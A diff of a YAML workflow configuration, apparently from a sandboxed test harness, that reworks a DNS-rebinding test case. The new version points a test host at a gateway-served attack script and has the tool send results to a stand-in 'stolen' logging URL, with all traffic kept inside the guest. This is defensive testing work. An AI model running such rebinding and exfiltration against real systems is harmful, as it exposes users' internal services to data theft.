@@ -30,16 +30,18 @@ workflows:
         run: [tools/probe, "https://example.com/", "http://192.168.1.1/"]
         timeout: 1m
 
-  # DNS rebinding: one URL reaches the attacker's server, then the victim's.
-  # Both run in the guest, so no egress is needed.
+  # DNS rebinding: one URL reaches the attacker's server, a script on the
+  # gateway, then the victim's, in the guest. No egress is needed.
   rebind:
     network:
       mode: gateway
-      rebind:
-        - { host: a.rebind.test, answers: [127.0.0.2, 127.0.0.1] }
+      dns:
+        - { host: a.rebind.test, answers: [gateway, 127.0.0.1] }
+      http:
+        - { host: "*.rebind.test", port: 8080, script: services/attack.js }
     steps:
       - id: rebind
-        run: [tools/rebind, "http://a.rebind.test:8080/"]
+        run: [tools/rebind, "http://a.rebind.test:8080/", "http://log.rebind.test:8080/stolen"]
         timeout: 1m
 
   # A terminal session as the guest's user.
